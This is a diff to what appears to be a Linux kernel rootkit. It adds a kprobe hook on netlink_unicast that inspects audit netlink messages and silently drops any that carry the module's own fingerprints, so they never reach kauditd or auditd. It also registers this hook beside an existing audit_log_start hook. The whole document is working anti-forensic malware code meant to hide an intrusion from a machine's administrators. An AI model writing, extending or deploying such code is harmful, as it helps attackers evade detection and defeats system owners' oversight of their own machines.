@@ -636,8 +636,38 @@ static notrace int hook_audit_log_start_kp(struct pt_regs *regs)
     return 0;   /* passthrough */
 }
 
+/* v8.8 (LF-2): <4.17 pure pre_handler on netlink_unicast — safe in
+ * INT3 context (no orig() call, no copy_to_user; consume_skb is
+ * atomic-safe per KPROBE_BACKEND.md). Drops audit skbs containing
+ * our module fingerprints before they reach kauditd/auditd. */
+static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
+{
+    struct sock *ssk  = (struct sock *)regs->di;
+    struct sk_buff *skb = (struct sk_buff *)regs->si;
+    struct nlmsghdr *nlh;
+    unsigned char *payload;
+    size_t payload_len;
+
+    if (!ssk || !skb || !is_audit_socket(ssk))
+        return 0;
+    if (!is_valid_netlink_msg(skb))
+        return 0;
+    nlh = (struct nlmsghdr *)skb->data;
+    payload     = NLMSG_DATA(nlh);
+    payload_len = nlmsg_len(nlh);
+    if (!payload || payload_len == 0 || payload_len > 65536)
+        return 0;
+    if (should_block_audit_msg((const char *)payload, payload_len)) {
+        atomic_inc(&blocked_audits);
+        consume_skb(skb);
+        return NCH_HIDE_ZERO;   /* skip netlink_unicast; caller sees 0 */
+    }
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
-    HOOK("audit_log_start", hook_audit_log_start_kp, NULL),
+    HOOK("audit_log_start",  hook_audit_log_start_kp,  NULL),
+    HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
 };
 #endif
 
